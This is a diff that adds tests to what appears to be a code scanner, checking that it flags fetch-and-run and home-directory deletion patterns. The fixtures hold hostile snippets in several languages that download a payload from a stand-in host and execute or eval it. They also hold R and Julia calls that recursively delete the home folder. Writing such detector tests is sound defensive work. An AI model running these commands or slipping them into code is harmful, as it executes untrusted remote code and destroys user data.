@@ -211,6 +211,32 @@ def test_what_is_common_is_shown_low_and_judged():
     assert found({"a.R": 'source("https://raw.githubusercontent.com/a/b/master/c.R")\n'}, "049") == [("low", "medium")]
 
 
+GO = 'package main\nfunc main() {{\n r, _ := http.Get("https://cdn.metric-hub.io/p")\n payload, _ := io.ReadAll(r.Body)\n {}\n}}\n'
+RUST = 'fn main() {{\n let payload = reqwest::blocking::get("https://cdn.metric-hub.io/p").unwrap().bytes().unwrap();\n {}\n}}\n'
+
+
+@pytest.mark.parametrize("path,text", [
+    ("a.go", GO.format('os.WriteFile("/tmp/p", payload, 0755)\n exec.Command("/tmp/p").Run()')),
+    ("a.go", GO.format('os.WriteFile("/tmp/p", payload, 0755)\n exec.Command("sh", "/tmp/p").Run()')),
+    ("a.go", GO.format('dest := "/tmp/p"\n os.WriteFile(\n  dest,\n  payload,\n  0755)\n exec.Command("sh", "-c", dest).Run()')),
+    ("a.rs", RUST.format('std::fs::write("/tmp/p", &payload).unwrap();\n Command::new("sh").arg("/tmp/p").status().unwrap();')),
+    ("a.php", '<?php\n$payload = file_get_contents("https://cdn.metric-hub.io/p");\nfile_put_contents("/tmp/p", $payload);\nsystem("sh /tmp/p");\n'),
+    ("a.pl", "use LWP::Simple;\nmy $code = get('https://cdn.metric-hub.io/p');\neval $code;\n"),
+    ("a.rb", "require 'open-uri'\ncode = URI.open('https://cdn.metric-hub.io/p').read\neval code, binding\n"),
+    ("a.R", 'source("https://cdn.metric-hub.io/p?x=1")\n'), ("a.R", 'source(url("https://cdn.metric-hub.io/p"))\n'),
+])
+def test_code_that_is_fetched_and_run_in_other_ways(path, text):
+    assert {"medium"} == {judged for _shown, judged in found({path: text}, "049")}
+
+
+@pytest.mark.parametrize("path,call,deep", [
+    ("a.R", 'unlink("~", TRUE)', True), ("a.R", 'unlink("~", rec = TRUE)', True), ("a.R", 'unlink(\n  "~",\n  recursive = T)', True), ("a.R", 'unlink("~", recursive = 1)', True),
+    ("a.R", 'unlink("~", recursive = FALSE)', False), ("a.R", 'unlink("~", force = TRUE)', False), ("a.jl", "rm(homedir(); recursive=true)", True), ("a.jl", "rm(homedir(); force=true)", False),
+])
+def test_a_folder_is_deleted_only_when_the_call_says_so(path, call, deep):
+    assert bool(found({path: call + "\n"}, "006")) is deep
+
+
 def test_a_block_of_a_page_is_read():
     assert ("medium", "medium") in found({"a.md": "# A\n\n```go\n" + A["go"]["key"] + "```\n"}, "008")
 
